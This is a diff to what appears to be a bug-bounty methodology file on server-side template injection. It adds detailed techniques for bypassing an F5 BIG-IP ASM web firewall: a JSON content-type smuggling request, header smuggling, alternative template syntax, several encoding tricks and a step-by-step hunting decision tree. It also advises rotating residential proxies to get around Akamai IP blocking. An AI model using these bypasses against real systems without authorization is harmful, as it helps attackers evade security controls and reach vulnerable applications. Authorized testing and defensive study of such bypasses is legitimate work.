@@ -230,6 +230,79 @@ $is
 {{/with}}
 ```
 
+## F5 BIG-IP ASM Bypass — when `${...}` is soft-blocked
+
+If a target is fronted by F5 BIG-IP ASM, the standard `${7*7}` probe will return HTTP 200 with body length **101** and content `<html><head><title>Request Rejected</title></head>...`. That's the F5 ASM **soft-block** for the EL/SSTI signature — NOT a 403, do not misclassify as "endpoint not vulnerable." Detect by body fingerprint, not status code.
+
+**Cookies confirming F5 ASM in front:** `TS019d407a` / `TS01ee32dc` / similar `TS[a-f0-9]{8}` pattern, `lb-N-p-NNN` persistence cookies.
+
+The F5 rule is **start-anchored on the literal `${`** after URL-decoding once. Validated bypass primitives (raw-socket verified 2026-05 against banking-grade F5 ASM deployment — see `rules/payloads.md` "F5 BIG-IP ASM Bypass Primitives" section for full list with curl examples):
+
+### Tier 1 — try first (most reliable, simplest)
+
+1. **JSON Content-Type smuggling** (Bugtraq 2015, F5 acknowledged "no fix in near term"):
+   ```http
+   POST /target/endpoint HTTP/1.1
+   Host: target
+   Content-Type: application/json
+   Content-Length: 16
+
+   q=%24%7B7%2A7%7D
+   ```
+   F5 routes through JSON parser, which doesn't URL-decode → rule misses. Backend gets the body. Works on `application/json`, `text/json`, `application/vnd.api+json`, `application/hal+json`, `application/ld+json` — anything containing the substring `json`.
+
+2. **Header smuggling** — F5 does NOT inspect these for the `${...}` rule:
+   - `User-Agent: Mozilla/5.0 ${7*7} test`
+   - `Cookie: tracking=${7*7}`
+   - `Accept-Language: en-US,${7*7}`
+   - F5 DOES inspect: `Referer`, `Origin`, `X-Forwarded-*`, `X-Real-IP`, `True-Client-IP`, `X-Originating-IP`, `Forwarded`, custom `X-*` headers — don't try those.
+
+3. **Alternative engine syntax** — F5's regex doesn't match these (no `${` substring or `${` not at start):
+   - Twig/Jinja/Handlebars: `{{7*7}}`
+   - Thymeleaf: `*{7*7}` or `[[${7*7}]]`
+   - Velocity: `#set($x=7*7)$x`
+   - Razor: `@(7*7)` or `@{var x=7*7;}@x`
+   - ERB: `<%= 7*7 %>` or `<%-= 7*7 -%>`
+   - FreeMarker: `<#assign x=7*7>${x}` (the `<#assign>` prefix means F5 doesn't anchor — `${x}` slips even though it contains `${`)
+   - Smarty: `{$x=7*7}{$x}`
+   - Pug: `#{7*7}` or `!{7*7}`
+
+   URL-encode special chars (`{`, `<`, `*`, etc.) before sending to avoid Tomcat URL-parser rejection. F5 still misses the encoded form.
+
+### Tier 2 — encoding tricks (require backend cooperation)
+
+4. **UTF-7 encoded `${7*7}`**: `+ACQAew-7*7+AH0-` — F5 doesn't decode UTF-7. Useful when target Java app (or any UTF-7-decoding stack) reaches the value.
+
+5. **Microsoft IIS-style `%u` encoding**: `?q=%uFE69%uFE5B7*7%uFE5D` (fullwidth `${7*7}`) — F5 doesn't decode `%uXXXX`. Useful on .NET / classic IIS backends.
+
+6. **HTML-entity-then-URL-encoded**: `?q=&%2336;&%23123;7*7&%23125;` — F5 sees ampersand strings, no match. Useful when backend HTML-decodes templated input.
+
+7. **Fullwidth Unicode `＄` (U+FF04)**: send as raw UTF-8 `\xef\xbc\x84` — F5 doesn't see `$`. Useful when backend NFKC-normalizes (common in Java input filters).
+
+### What F5 still catches (verified blocked — don't waste time)
+
+- Standard `${...}` anywhere in path or query
+- URL-encoded `%24%7B...%7D`, double-URL-encoded `%2524%257B...`
+- Whitespace inside braces: `${ 7*7 }`, `${\n7*7\n}`, `${\t7*7\t}`
+- Zero-width chars between `$` and `{`: `\x00`, ZWSP, ZWJ, RLO, BOM, soft hyphen, tab, CR
+- Path-based: `/api/${7*7}`, `/wb-sessions/${7*7}/config`
+- Matrix params: `/path;${7*7}`, `/path;jsessionid=${7*7}`
+- HTML-entity-without-URL-encoding (literal `${` still present): `${&#55;&#42;&#55;}`
+- Backslash escape: `$\\{7*7\\}`
+
+### Decision tree for an SSTI hunt behind F5 ASM
+
+1. Send standard `?q=${7*7}` → if 101-byte soft-block, F5 confirmed.
+2. Try Tier 1.1 (JSON smuggling) on the most-likely Java/Spring target — fastest, most reliable. If body delivered to app → bypass achieved at WAF layer.
+3. If endpoint accepts JSON only, Tier 1.3 (alt engine) per detected backend stack.
+4. If you can't change Content-Type (GET endpoints), Tier 1.2 (header smuggling) IF target reflects/logs/templates User-Agent or Cookie value.
+5. If Tier 1 all fails, Tier 2 (encoding tricks) — only useful if backend does the matching decoder.
+6. Bypass alone is informational. Stack with a real templating engine sink to make it a paid finding.
+
+### Akamai (Kona + Bot Manager) — verified NOT bypassable from a flagged source IP
+
+For completeness: TLS fingerprint matching via `curl_cffi` (Chrome/Firefox/Edge/Safari profiles) and real Firefox via `camoufox` both return `Access Denied` (`errors.edgesuite.net` reference) when the source IP is flagged. Akamai blocks via **IP reputation**, not TLS or payload pattern. To bypass Akamai, use a clean residential proxy or rotate to an unflagged IP — not a payload-side problem.
+
 ## Testing Methodology
 
 ### For any suspected SSTI sink
